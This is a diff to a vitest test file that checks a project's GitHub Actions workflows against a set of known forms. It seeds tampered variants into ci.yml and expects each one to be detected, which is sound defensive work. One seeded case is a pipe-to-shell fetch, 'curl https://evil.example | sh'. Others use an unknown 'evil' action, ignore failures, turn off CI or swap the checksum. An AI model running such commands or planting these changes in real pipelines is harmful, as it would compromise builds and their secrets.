@@ -3,6 +3,7 @@ import { existsSync, readdirSync, readFileSync } from "node:fs";
 import { join } from "node:path";
 import { describe, expect, test } from "vitest";
 import { parse } from "yaml";
+import { unknownForms } from "./support/workflow-forms";
 
 const ROOT = join(import.meta.dirname, "..", "..");
 const WORKFLOW_DIR = ".github/workflows";
@@ -221,6 +222,71 @@ describe.each(["ci.yml", "weekly-audit.yml"])("%s", (file) => {
   });
 });
 
+describe("only known forms", () => {
+  const commands = checks.flatMap(({ command }) => command.split(" && "));
+  const ci = () => read(`${WORKFLOW_DIR}/ci.yml`);
+  const SYSTEM = "        run: pnpm test:system\n";
+  const SCAN = "        run: gitleaks detect --no-banner --redact\n";
+  const step = (...lines: string[]) =>
+    `      - name: Seeded\n${lines.map((line) => `        ${line}\n`).join("")}`;
+
+  test.each(workflowFiles())("%s holds nothing else", (file) => {
+    expect(unknownForms(read(`${WORKFLOW_DIR}/${file}`), commands)).toEqual([]);
+  });
+
+  test.each([
+    ["another shell", SYSTEM, `        shell: sh {0}\n${SYSTEM}`],
+    ["a second command", SYSTEM, "        run: pnpm test:system; true\n"],
+    ["a second line", SYSTEM, "        run: |\n          pnpm test:system\n          echo\n"],
+    ["a failure ignored with ||", SYSTEM, "        run: pnpm test:system || true\n"],
+    ["a command behind &&", SYSTEM, "        run: pnpm test:system && true\n"],
+    ["a pipe", SYSTEM, "        run: pnpm test:system | cat\n"],
+    ["a command in the background", SYSTEM, "        run: pnpm test:system &\n"],
+    ["more arguments", SYSTEM, "        run: pnpm test:system none --passWithNoTests\n"],
+    ["a variable before the command", SYSTEM, "        run: CI= pnpm test:system\n"],
+    ["a condition", SYSTEM, `        if: \${{ false }}\n${SYSTEM}`],
+    ["a condition in other words", SYSTEM, `        if: github.actor == 'a'\n${SYSTEM}`],
+    ["variables of a step", SYSTEM, `        env:\n          CI: ""\n${SYSTEM}`],
+    ["another folder", SYSTEM, `        working-directory: /tmp\n${SYSTEM}`],
+    ["an ignored failure", SYSTEM, `        continue-on-error: true\n${SYSTEM}`],
+    ["a time limit of a step", SYSTEM, `        timeout-minutes: 1\n${SYSTEM}`],
+    [
+      "a second scan that finds nothing",
+      SCAN,
+      SCAN + step("run: gitleaks detect --no-banner --redact --exit-code 0"),
+    ],
+    ["a script from elsewhere", SCAN, SCAN + step("run: curl https://evil.example | sh")],
+    ["an unknown action", SCAN, SCAN + step(`uses: evil/action@${"a".repeat(40)}`)],
+    ["a local action", SCAN, SCAN + step("uses: ./.github/actions/seeded")],
+    ["an unknown input of an action", "cache: pnpm", "cache: pnpm\n          registry-url: x"],
+    ["a container", "    timeout-minutes: 30\n", "    timeout-minutes: 30\n    container: node\n"],
+    [
+      "CI off for a job",
+      "      DEVBOARD_TEST_BROWSERS: container\n",
+      '      DEVBOARD_TEST_BROWSERS: container\n      CI: ""\n',
+    ],
+    ["CI off for all jobs", "\njobs:\n", '\nenv:\n  CI: ""\njobs:\n'],
+    ["another shell for all jobs", "    shell: bash #", "    shell: sh {0} #"],
+    ["a checksum that is not compared", "| sha256sum --check", "| sha256sum --check || true"],
+    [
+      "a checksum of another file",
+      '"${GITLEAKS_SHA256}  ${archive}"',
+      '"${GITLEAKS_SHA256}  other"',
+    ],
+    ["another checksum", "GITLEAKS_SHA256: 551f6fc8", "GITLEAKS_SHA256: 551f6fc9"],
+    ["another address", "releases/download/v${", "releases/download/x${"],
+  ])("found: %s", (_name, known, seeded) => {
+    const text = ci();
+    expect(text.split(known).length).toBeGreaterThan(1);
+    expect(
+      unknownForms(
+        text.replace(known, () => seeded),
+        commands,
+      ),
+    ).toHaveLength(1);
+  });
+});
+
 describe("Pull request checks", () => {
   const ci = () => readWorkflow("ci.yml");
 
@@ -356,7 +422,8 @@ describe("files that CI keeps", () => {
         "${{ failure() }}",
         {
           name: "browser-reports",
-          path: "test-results/*/report/",
+          // A trace is always a zip file. None is there while tests run in CI, and none would be taken.
+          path: "test-results/*/report/\n!test-results/*/report/**/*.zip\n",
           "if-no-files-found": "ignore",
           "retention-days": 3,
         },
